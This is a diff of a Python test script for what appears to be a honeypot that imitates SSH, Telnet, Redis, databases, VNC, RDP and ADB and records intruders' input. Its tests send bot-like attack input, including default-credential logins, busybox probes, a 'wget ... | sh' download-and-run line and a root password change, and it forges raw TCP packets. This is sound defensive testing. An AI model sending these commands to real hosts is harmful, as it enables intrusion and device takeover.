@@ -4,7 +4,7 @@
 check.py ADDRESS GROUP [--sources 10.99 --dev trap0]
 Groups that need many clients add source addresses to --dev (needs root there).
 """
-import argparse, base64, ftplib, gzip, json, os, random, smtplib, socket, ssl, subprocess, sys, threading, time
+import argparse, base64, ftplib, gzip, json, os, pty, random, select, smtplib, socket, ssl, struct, subprocess, sys, threading, time
 
 p = argparse.ArgumentParser()
 p.add_argument("host")
@@ -96,50 +96,6 @@ def protocols():
                 alive = False
         got[port] = (data, alive)
 
-    def telnet(src):
-        s = connect(23, src, timeout=20)
-        s.sendall(b"\xff\xfd\x01\xff\xfa\x18\x00xterm\xff\xf0")
-        data = b""
-        def until(word):
-            nonlocal data
-            while word not in data:
-                data += s.recv(64)
-        until(b"login:")
-        s.sendall(b"ro<b>ot\r\n")
-        until(b"Password: ")
-        got["name"] = json.dumps(stats()["log"])
-        s.sendall(b"hunter2secret\r\n")
-        until(b"Login incorrect")
-        data = b""
-        until(b"login:")
-        s.sendall(b"root\r\nxc3511\r\n")
-        until(b"# ")
-        s.sendall(b"enable\r\necho root:s3cretword|chpasswd\r\nsu\r\ns3cretword\r\nwget http://1.2.3.4/x.sh\r\n")
-        time.sleep(1)
-        got["telnet"] = json.dumps(stats())
-
-    def redis(src):
-        time.sleep(3)  # after the burst, or the log of 16 events is too short
-        s = connect(6379, src)
-        s.sendall(b"*3\r\n$6\r\nCONFIG\r\n$3\r\nSET\r\n$8\r\nsome\r\nxy\r\n*2\r\n$4\r\nAUTH\r\n$10\r\ns3cretword\r\n")
-        s.sendall(b"INFO server\r\nconfig set masterauth s3cretword\r\n")
-        time.sleep(1)
-        got["redis"] = [e[5] for e in stats()["log"] if e[1] == 3]
-        time.sleep(35)
-
-    def postgres(src):
-        s = connect(5432, src)
-        s.sendall(b"\0\0\0\x08\x04\xd2\x16\x2f")
-        first = s.recv(10)
-        s.sendall(b"\0\0\0\x2a\0\x03\0\0database\0shop\0us")
-        time.sleep(0.2)
-        s.sendall(b"er\0post<gres\0\0")
-        s.settimeout(3)
-        got["postgres"] = first + s.recv(10)
-        got["postgres name"] = [e[5] for e in stats()["log"] if e[1] == 2]
-        time.sleep(35)
-        got["postgres open"] = is_open(s)
-
     def tls(src):
         s = connect(443, src)
         s.settimeout(None)
@@ -149,8 +105,6 @@ def protocols():
             got["tls"] = e
 
     clients = {
-        "ssh": ["ssh", "-F", "none", "-o", "StrictHostKeyChecking=no", "-o", "BatchMode=yes",
-                "-o", "UserKnownHostsFile=/dev/null", f"root@{a.host}"],
         "curl": ["curl", "-s", "-o", "/dev/null", f"http://{a.host}/.env"],
         "curl https": ["curl", "-sk", "-o", "/dev/null", f"https://{a.host}/"],
         "curl 8080": ["curl", "-s", "-o", "/dev/null", f"http://{a.host}:8080/admin.php"],
@@ -162,7 +116,6 @@ def protocols():
     ports = [22, 2222, 2323, 8080, 21, 25, 3306, 6379, 5900, 443, 445, 3389, 5555, 2375, 5432]
     workers = [threading.Thread(target=listen, args=(q, source(i), 42, b"GET / HTTP/1.1\r\n\r\n" if q in (8080, 2375) else b""))
                for i, q in enumerate(ports)]
-    workers += [threading.Thread(target=f, args=(source(50 + i),)) for i, f in enumerate((telnet, redis, postgres))]
     threads.append(threading.Thread(target=tls, args=(source(60),), daemon=True, name="ssl"))
     for t in threads + workers:
         t.start()
@@ -179,24 +132,255 @@ def protocols():
         check(t.is_alive(), f"Python {t.name} still stuck")
     for q in ports:
         check(got[q][1] and len(got[q][0]) > 1, f"port {q} still open, {len(got[q][0])} bytes in 42 s")
-    lines = (got[22][0] + got[2222][0]).split(b"\r\n")
-    check(not any(x.startswith(b"SSH-") for x in lines), "no SSH line starts with SSH-")
-    check(got[3306][0].startswith(b"\xff\xff\xff\x00\x0a"), "MySQL header")
+    check(got[22][0].startswith(b"SSH-2.0-"), "SSH version")
+    check(got[3306][0].startswith(b"\x4e\0\0\0\x0a5.7") and got[3306][0][82:].startswith(b"\1\0\0"), "MySQL greeting, silent client gets more")
     check(got[6379][0].startswith(b"$536870912\r\n"), "Redis header")
-    check(b"RFB 003.008\n".startswith(got[5900][0][:12]), "VNC version, byte by byte")
+    check(got[5900][0].startswith(b"RFB 003.008\n"), "VNC version")
     check(got[21][0].startswith(b"220-") and got[25][0].startswith(b"220-"), "FTP and SMTP lines")
-    check(got["postgres"] == b"NE\0\0\x75\x30" and got["postgres open"], f"PostgreSQL refuses encryption, then sends an endless error: {got['postgres']}")
-    check("post_gres" in got["postgres name"], f"PostgreSQL user name logged: {got['postgres name']}")
-    check(got[5432][0].startswith(b"E\0\0\x75\x30"), "PostgreSQL traps silent clients too")
+    check(got[5432][0][:1] == b"N", "PostgreSQL traps silent clients too")
     check(b"200 OK" in got[8080][0] and got[8080][0].count(b"<p>") > 3, "endless web page")
-    check(got["redis"][::-1][-4:] == ["CONFIG SET some__xy", "AUTH ...", "INFO server", "config ..."], f"Redis commands: {got['redis']}")
-    s = json.loads(got["telnet"])
-    sent = [e[5] for e in s["log"] if e[1] == 3 and e[2] == 1][::-1]
-    check(sent == ["enable", "echo ...", "su", "wget http://1.2.3.4/x.sh"], f"Telnet commands: {sent}")
-    check(s["pass"] == [["xc3511", 1]] and s["other"] == 1, f"passwords: {s['pass']}, other {s['other']}")
-    text = got["name"] + got["telnet"] + json.dumps(got["redis"]) + json.dumps(stats())
-    check("ro_b_ot" in text, "login name shown, filtered")
-    check("hunter2" not in text and "s3cret" not in text, "password not shown")
+
+
+def typed(kind, trap):
+    """What was typed there, oldest first. Kinds: 0 login, 1 name, 2 command."""
+    return [(e[4], e[5]) if kind == 0 else e[4 + kind // 2] for e in stats()["typed"] if e[1:3] == [kind, trap]][::-1]
+
+
+def works(user, password):
+    """The logins that succeed at the first try, see shell.c."""
+    h = 2166136261
+    for c in (user + password).encode():
+        h = (h ^ c) * 16777619 % 2**32
+    return (h >> 8) % 3 == 0
+
+
+GOOD = next(p for p in ("pw%d" % i for i in range(99)) if works("root", p))
+BAD = [p for p in ("no%d" % i for i in range(99)) if not works("root", p)]
+
+
+def until(s, word, seconds=15):
+    s.settimeout(seconds)
+    data = b""
+    try:
+        while word not in data:
+            chunk = s.recv(4096)
+            if not chunk:
+                break
+            data += chunk
+    except OSError:
+        pass
+    return data
+
+
+def telnet():
+    s = connect(23, source(1))
+    start = time.time()
+    s.sendall(b"\xff\xfd\x01\xff\xfa\x18\x00xterm\xff\xf0")
+    check(b"login:" in until(s, b"login: ") and time.time() - start < 1, f"prompt after {time.time() - start:.1f} s")
+    for i, p in enumerate((BAD[0], 'q"u\\o<t>e!')):
+        s.sendall(b"root\r\n" if i else b"ro<b>ot\r\n")
+        until(s, b"Password: ")
+        s.sendall(p.encode() + b"\r\n")
+        if i == 0:
+            check(b"Login incorrect" in until(s, b"login: "), "first password refused")
+    until(s, b"login: ", 4)
+    s.sendall(b"root\r\nxc3511\r\n")
+    check(b"# " in until(s, b"# "), "a later one works")
+    check(typed(0, 1)[:2] == [("ro<b>ot", BAD[0]), ("root", 'q"u\\o<t>e!')], f"passwords shown as typed: {typed(0, 1)}")
+    talk = [(b"enable", b"# "), (b"/bin/busybox ECCHI", b"ECCHI: applet not found"), (b"cd /tmp; uname -m && /bin/busybox MIRAI", b"MIRAI: applet"),
+            (b"echo -e '\\x6b\\x61\\x6d\\x69'", b"kami"), (b"cat /proc/mounts", b"rootfs"), (b"cat /bin/echo", b"\x7fELF"), (b"foo\x08\x08bar", b"fbar: not found")]
+    for sent, want in talk:
+        s.sendall(sent + b"\r\n")
+        got = until(s, want)
+        check(want in got, f"{sent.decode()!r} gets {got[:60]}")
+    s.sendall(b"A" * 1000 + b"\r\nwget http://1.2.3.4/x.sh -O- | sh\r\n")
+    check(b"Connecting" in until(s, b"Connecting"), "download never finishes")
+    got = typed(2, 1)
+    check(got[0] == "enable" and "fbar" in got and got[-1] == "wget http://1.2.3.4/x.sh -O- | sh" and len(got[-2]) == 127, f"commands logged, long one cut: {got}")
+
+    s2 = connect(23, source(2))  # sends everything at once, like some worms
+    s2.sendall(f"root\r\n{GOOD}\r\nsh\r\n".encode() + b"/bin/busybox CORONA\r\n")
+    check(b"CORONA: applet not found" in until(s2, b"found"), "works without waiting for prompts")
+    s = stats()
+    check([GOOD, 1, "root"] in s["pass"] and s["logins"] == 4, f"most tried passwords: {s['pass']}")
+    check(len(s["ran"]) == 8 and ["/bin/busybox CORONA", 1] in s["ran"] and s["commands"] > 10, f"most used commands: {len(s['ran'])} shown of {s['commands']}")
+
+    f = connect(21, source(3))
+    f.sendall(b"USER anonymous\r\nPASS me@example.com\r\nSYST\r\n")
+    time.sleep(0.5)
+    check(typed(0, 3) == [("anonymous", "me@example.com")] and typed(2, 3) == ["SYST"], f"FTP login logged: {typed(0, 3)}")
+    many = connect(23, source(4))
+    many.sendall(b"".join(b"root\r\nmany%d\r\n" % i for i in range(3)) + b"id\r\n" * 60)
+    time.sleep(1)
+    check(is_open(many) and stats()["ran"][0] == ["id", 30], f"no more than 30 commands per bot: {stats()['ran'][0]}")
+
+
+def ssh_run(password, *args, src=None, seconds=20, extra=(), stdin=subprocess.DEVNULL):
+    return subprocess.Popen(["timeout", str(seconds), "sshpass", "-p", password, "ssh", "-F", "none", "-b", src or source(1), "-o", "StrictHostKeyChecking=no",
+                             "-o", "UserKnownHostsFile=" + a.console + ".hosts", "-o", "LogLevel=ERROR", "-o", "PubkeyAuthentication=no", *extra, f"root@{a.host}", *args],
+                            stdin=stdin, stdout=subprocess.PIPE, stderr=subprocess.STDOUT)
+
+
+def ssh():
+    p = ssh_run(GOOD, "uname -a; id")
+    out = p.communicate()[0]
+    check(b"armv7l" in out and b"uid=0" in out and p.returncode == 0, f"login with password and a command: {out[-60:]}")
+    check(typed(0, 0) == [("root", GOOD)] and typed(2, 0) == ["uname -a; id"], f"both logged: {typed(0, 0)} {typed(2, 0)}")
+    p = ssh_run(GOOD, "wget http://1.2.3.4/x")
+    slow = ssh_run(GOOD, "id", src=source(2), extra=("-c", "aes128-ctr", "-m", "hmac-sha2-256"))
+    shell = ssh_run(GOOD, src=source(3), extra=("-tt",), stdin=subprocess.PIPE)
+    wrong = ssh_run(BAD[0], "id", src=source(4))
+    time.sleep(6)
+    shell.stdin.write(b"ls\r/bin/busybox X\r")
+    shell.stdin.flush()
+    time.sleep(12)
+    check(p.poll() is None, "a download holds the client")
+    shell.kill()
+    subprocess.run(["pkill", "-f", source(3)])
+    check(wrong.wait(10) == 5 and ("root", BAD[0]) in typed(0, 0), f"wrong password refused: {wrong.returncode}")
+    check("ls" in typed(2, 0) and "/bin/busybox X" in typed(2, 0), f"typed in a terminal: {typed(2, 0)}")
+    check(slow.returncode in (0, None) and b"uid=0" in slow.communicate()[0], "second client at the same time")
+
+    s = connect(22, source(9))
+    s.sendall(b"SSH-2.0-Go\r\n")
+    hello = until(s, b"none")
+    check(hello.startswith(b"SSH-2.0-") and b"ecdsa-sha2-nistp256" in hello, "version and offer at once")
+    bad = [b"\0\0\0\0" * 20, b"\xff" * 5000, struct.pack(">IB", 12, 200) + bytes(3000), struct.pack(">IBB", 12, 4, 30) + bytes(10) * 50, b"\0\0\x9c\x3c\x04\x14" + bytes(60000)]
+    held = []
+    for i, x in enumerate(bad):
+        held.append(connect(22, source(10 + i)))
+        held[-1].sendall(b"SSH-2.0-x\r\n" + x)
+    rnd = random.Random(2)
+    for i in range(60):
+        c = connect(22, source(20 + i % 20))
+        c.sendall(b"SSH-2.0-x\n" * (i % 2) + rnd.randbytes(700) + struct.pack(">IBB", 268, 6, 20) + rnd.randbytes(600))
+        c.close()
+    time.sleep(1)
+    check(sum(map(is_open, held)) == len(bad), "broken packets are held as well")
+    crowd = [connect(22, source(50 + i // 4)) for i in range(40)]
+    time.sleep(2)
+    first = [c.recv(4096) for c in crowd]
+    real = sum(x.startswith(b"SSH-") for x in first)
+    check(0 < real <= 16 and all(first), f"{real} of 40 get a conversation, the rest the simple trap")
+    for c in crowd + held + [s]:
+        c.close()
+    time.sleep(1)
+    out = ssh_run(GOOD, "id").communicate()[0]
+    check(b"uid=0" in out, "sessions are free again, same host key")
+
+
+def talk():
+    def exact(s, n):
+        data = b""
+        s.settimeout(12)
+        while len(data) < n:
+            chunk = s.recv(n - len(data))
+            if not chunk:
+                break
+            data += chunk
+        return data
+
+    done = {}
+
+    def redis():
+        s = connect(6379, source(1))
+        s.sendall(b"*2\r\n$4\r\nAUTH\r\n$10\r\ns3cretword\r\nPING\r\n*3\r\n$6\r\nCONFIG\r\n$3\r\nSET\r\n$8\r\nsome\r\nxy\r\n")
+        ok = until(s, b"PONG\r\n+OK\r\n") == b"+OK\r\n+PONG\r\n+OK\r\n"
+        s.sendall(b"INFO server\r\n")
+        done["Redis"] = (ok and b"redis_version" in until(s, b"redis_version"), s, 6)
+
+    def mysql():
+        s = connect(3306, source(2))
+        hello = exact(s, 4 + 0x4e)
+        s.sendall(struct.pack("<I", 1 << 24 | 40) + bytes(32) + b"shop<\0\0x")
+        ok = exact(s, 11)
+        s.sendall(b"\x11\0\0\0\3SELECT @@version")
+        big = exact(s, 9)
+        done["MySQL"] = (hello.endswith(b"native_password\0") and ok[:5] == b"\7\0\0\2\0" and big == b"\1\0\0\1\1\xff\xff\xff\2", s, 5)
+
+    def postgres():
+        s = connect(5432, source(3))
+        s.sendall(b"\0\0\0\x08\x04\xd2\x16\x2f")
+        first = exact(s, 1)
+        s.sendall(b"\0\0\0\x26\0\x03\0\0database\0shop\0us")
+        time.sleep(0.2)
+        s.sendall(b"er\0post<gres\0\0")
+        ask = exact(s, 9)
+        s.sendall(b"p\0\0\0\x0chunter2\0")
+        ready = until(s, b"Z\0\0\0\5I")
+        s.sendall(b"Q\0\0\0\x0dSELECT 1\0")
+        done["PostgreSQL"] = (first == b"N" and ask == b"R\0\0\0\x08\0\0\0\3" and ready.startswith(b"R\0\0\0\x08\0\0\0\0") and exact(s, 1) == b"N", s, 13)
+
+    def vnc():
+        s = connect(5900, source(4))
+        version = exact(s, 12)
+        s.sendall(version)
+        types = exact(s, 2)
+        s.sendall(b"\1")
+        result = exact(s, 4)
+        s.sendall(b"\1")
+        done["VNC"] = (types == b"\1\1" and result == bytes(4) and exact(s, 28)[-4:] == b"x11 " and exact(s, 16)[:4] == b"\0\0\0\1", s, 7)
+
+    def old_vnc():
+        s = connect(5900, source(5))
+        exact(s, 12)
+        s.sendall(b"RFB 003.003\n")
+        types = exact(s, 4)
+        s.sendall(b"\1")
+        done["old VNC"] = (types == b"\0\0\0\1" and exact(s, 28)[-4:] == b"x11 ", s, 7)
+
+    def rdp():
+        s = connect(3389, source(6))
+        cookie = b"Cookie: mstshash=Admin\r\n"
+        s.sendall(struct.pack(">BBHB", 3, 0, 19 + len(cookie), 14 + len(cookie)) + b"\xe0\0\0\0\0\0" + cookie + b"\1\0\x08\0\3\0\0\0")
+        answer = exact(s, 19)
+        s.sendall(b"\x16\3\1\0\5hello")
+        done["Remote Desktop"] = (answer[11:] == b"\2\0\x08\0\1\0\0\0" and exact(s, 1) == b"\x16", s, 10)
+
+    def old_rdp():
+        s = connect(3389, source(7))
+        s.sendall(b"\3\0\0\x0b\6\xe0\0\0\0\0\0")
+        answer = exact(s, 11)
+        s.sendall(b"\3\0")
+        done["old Remote Desktop"] = (answer[:6] == b"\3\0\0\x0b\6\xd0" and exact(s, 1) == b"\3", s, 10)
+
+    def adb():
+        def packet(cmd, x, y, data):
+            n = struct.unpack("<I", cmd)[0]
+            return struct.pack("<6I", n, x, y, len(data), sum(data), n ^ 0xffffffff) + data
+        s = connect(5555, source(8))
+        s.sendall(packet(b"CNXN", 1 << 24, 4096, b"host::\0"))
+        head = exact(s, 24)
+        name = exact(s, struct.unpack("<I", head[12:16])[0])
+        whole = packet(b"OPEN", 7, 0, b"shell:cd /data/local/tmp; id\0")
+        s.sendall(whole[:10])
+        time.sleep(0.2)
+        s.sendall(whole[10:])
+        reply = exact(s, 48)
+        done["Android debug"] = (name.startswith(b"device::") and sum(name) == struct.unpack("<I", head[16:20])[0] and reply[:4] == b"OKAY"
+                                 and struct.unpack("<I", reply[8:12])[0] == 7 and reply[24:28] == b"WRTE", s, 11)
+
+    def smb():
+        s = connect(445, source(9))
+        s.sendall(b"\0\0\0\x10\xffSMBr" + bytes(11))
+        start = time.time()
+        first = exact(s, 1)
+        done["Windows files"] = (first == b"\0" and time.time() - start > 3, s, 9)
+
+    jobs = [redis, mysql, postgres, vnc, old_vnc, rdp, old_rdp, adb, smb]
+    threads = [threading.Thread(target=j) for j in jobs]
+    for t in threads:
+        t.start()
+    for t in threads:
+        t.join()
+    time.sleep(12)
+    for name, (ok, s, _) in sorted(done.items()):
+        check(ok and is_open(s), f"{name}: talks as it should, then holds on")
+    check(len(done) == len(jobs), "all conversations finished")
+    check(typed(0, 6) == [("default", "s3cretword")] and typed(2, 6) == ["PING", "CONFIG SET some??xy", "INFO server"], f"Redis: {typed(0, 6)} {typed(2, 6)}")
+    check(typed(1, 5) == ["shop<"] and typed(2, 5) == ["SELECT @@version"], f"MySQL: {typed(1, 5)} {typed(2, 5)}")
+    check(typed(1, 13) == ["post<gres"] and typed(0, 13) == [("post<gres", "hunter2")] and typed(2, 13) == ["SELECT 1"], f"PostgreSQL: {typed(0, 13)} {typed(2, 13)}")
+    check(typed(1, 10) == ["Admin"] and typed(2, 11) == ["shell:cd /data/local/tmp; id"], f"RDP {typed(1, 10)}, ADB {typed(2, 11)}")
 
 
 def limits():
@@ -311,11 +495,78 @@ def load():
     check(stats()["now"] == top, f"fills to {top} a second time")
 
 
+def stop_reading(sock, port):
+    """Tells the server, in the name of this connection, that our buffer is full."""
+    ip, own = sock.getsockname()
+    sniff = socket.socket(socket.AF_PACKET, socket.SOCK_DGRAM, socket.htons(0x0800))
+    sniff.bind((a.dev, 0))
+    sniff.settimeout(30)
+    while True:
+        p = sniff.recv(2000)
+        t = p[(p[0] & 15) * 4:struct.unpack("!H", p[2:4])[0]]
+        if p[9] == 6 and struct.unpack("!HH", t[:4]) == (port, own) and len(t) > (t[12] >> 4) * 4:
+            break
+    seq, ack = struct.unpack("!II", t[4:12])
+    subprocess.run(["ip", "addr", "del", ip + "/32", "dev", a.dev], check=True)  # and gone
+    head = struct.pack("!HHIIBBHHH", own, port, ack, seq + len(t) - (t[12] >> 4) * 4 & 0xffffffff, 0x50, 0x10, 0, 0, 0)
+    pseudo = socket.inet_aton(ip) + socket.inet_aton(a.host) + struct.pack("!BBH", 0, 6, 20)
+    total = sum(struct.unpack("!16H", pseudo + head))
+    total = (total & 0xffff) + (total >> 16)
+    head = head[:16] + struct.pack("!H", ~(total + (total >> 16)) & 0xffff) + head[18:]
+    packet = struct.pack("!BBHHHBBH4s4s", 0x45, 0, 40, 1, 0, 64, 6, 0, socket.inet_aton(ip), socket.inet_aton(a.host))
+    raw = socket.socket(socket.AF_INET, socket.SOCK_RAW, socket.IPPROTO_RAW)
+    for _ in range(3):
+        raw.sendto(packet + head, (a.host, 0))
+
+
+def unsure_ssh(src):
+    """A real client that stops halfway the handshake, to ask whether the host key is right."""
+    pid, fd = pty.fork()
+    if pid == 0:
+        os.execvp("ssh", ["ssh", "-F", "none", "-b", src, "-o", "StrictHostKeyChecking=ask", "-o", "UserKnownHostsFile=/dev/null",
+                          "-o", "PubkeyAuthentication=no", "root@" + a.host])
+    return fd, read_until(fd, b"continue connecting", 15)
+
+
+def read_until(fd, text, seconds):
+    data, end = b"", time.time() + seconds
+    while text not in data and time.time() < end:
+        if select.select([fd], [], [], 0.5)[0]:
+            try:
+                data += os.read(fd, 4096)
+            except OSError:
+                break
+    return text in data
+
+
+def silent():
+    (stuck, asks), (alive, asks2) = unsure_ssh(source(1)), unsure_ssh(source(2))
+    check(asks and asks2, "two ssh clients wait for a yes")
+    full = connect(8080, source(3))
+    full.sendall(b"GET /full HTTP/1.1\r\n\r\n")
+    stop_reading(full, 8080)
+    subprocess.run(["ip", "addr", "del", f"{a.sources}.1.2/32", "dev", a.dev], check=True)
+    start = time.time()
+    here = lambda: [b[3] for b in stats()["bots"]]
+    left = {}
+    while time.time() - start < 48:
+        now = here()
+        for n, what in (2, "ssh"), (4, "full"):
+            if f"{a.sources}.1.{n}" not in now:
+                left.setdefault(what, round(time.time() - start))
+        time.sleep(1)
+    check("ssh" in left, f"ssh client gone halfway the handshake: noticed after {left.get('ssh')} s")
+    check(left.get("full", 0) >= 15, f"vanished with a full buffer: noticed after {left.get('full')} s")
+    os.write(alive, b"yes\n")
+    check(read_until(alive, b"assword", 10), "the other ssh client can still log in after a long wait")
+
+
 def vanish():
     held, ips = [], set()
+    ports = [22, 23, 8080, 21, 25, 3306, 6379, 5900, 443, 445, 3389, 5555, 5432, 2375]
     for n in range(200):
         ips.add(source(n // 4))
-        held.append(connect([22, 23, 8080, 3306, 5900, 25][n % 6], source(n // 4)))
+        held.append(connect(ports[n % len(ports)], source(n // 4)))
     time.sleep(2)
     check(stats()["now"] == 200, "200 bots held")
     for ip in ips:  # their packets now go nowhere, like a pulled cable
@@ -391,10 +642,10 @@ def persist():
     head, _ = http(b"GET /reset HTTP/1.1\r\nHost: x\r\n\r\n")
     check(b"303" in head and b"Location: /\r\n" in head, "/reset leads back to the page")
     s = stats()
-    check(s["caught"] == s["wasted"] == s["now"] == 0 and not s["log"] and not s["top"], "/reset clears everything")
+    check(s["caught"] == s["wasted"] == s["now"] == 0 and not s["log"] and not s["top"] and not s["typed"] and not s["ran"], "/reset clears everything")
 
     held = [connect(p, source(1)) for p in (22, 23, 6379)]
-    held[2].sendall(b"INFO keepme\r\n")
+    held[2].sendall(b"INFO keepme\r\nAUTH keepme\r\n")
     time.sleep(2)
     http(b"GET /reset HTTP/1.1\r\nHost: x\r\n\r\n")
     s = stats()
@@ -404,7 +655,7 @@ def persist():
     decoy.sendall(b"GET /reset HTTP/1.1\r\nHost: x\r\n\r\n")
     time.sleep(0.5)
     check(stats()["caught"] == 4, "/reset on port 80 is just a trap")
-    held[2].sendall(b"INFO again\r\n")
+    held[2].sendall(b"INFO again\r\nAUTH bob s3cret\r\n")
     time.sleep(1)
     held[2].close()
     time.sleep(5)  # longer than the save interval of the Linux build
@@ -423,6 +674,8 @@ def restored():
     check(s["top"] == old["top"] and s["top"], f"longest visits survive: {s['top']}")
     check([e[1:] for e in s["log"]] == [e[1:] for e in old["log"]] and all(0 <= e[0] < 60 for e in s["log"]),
           f"events survive, newest {s['log'][0][0]} s ago")
+    check(all(s[k] == old[k] and s[k] for k in ("pass", "ran", "logins", "commands")) and [e[1:] for e in s["typed"]] == [e[1:] for e in old["typed"]],
+          f"passwords and commands survive: {s['pass']} {s['ran']}")
 
 
 def damaged():
